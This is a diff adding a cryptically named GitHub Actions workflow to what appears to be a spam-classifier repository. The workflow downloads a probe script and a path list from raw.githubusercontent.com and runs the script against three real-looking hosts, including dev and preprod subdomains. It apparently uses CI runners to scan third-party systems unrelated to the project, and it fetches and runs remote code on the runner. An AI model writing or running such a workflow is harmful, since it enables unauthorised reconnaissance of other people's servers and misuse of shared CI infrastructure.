@@ -1,0 +1,22 @@
+name: i14613
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - run: |
+          set -u
+          RAW=https://raw.githubusercontent.com/chibexme/spam-classifier-ml/main/i14613
+          curl -s --max-time 25 "$RAW/probe.py" -o /tmp/probe.py
+          curl -s --max-time 25 "$RAW/paths.txt" -o /tmp/paths.txt
+          wc -l /tmp/paths.txt; head -3 /tmp/probe.py
+          cd /tmp
+          for h in subsonic.com dev.subsonic.com preprod.subsonic.com; do
+            echo "##### HOST $h #####"
+            timeout 900 python3 -u probe.py "$h" || echo "ERRHOST $h"
+          done
+          echo "===== ALLDONE ====="
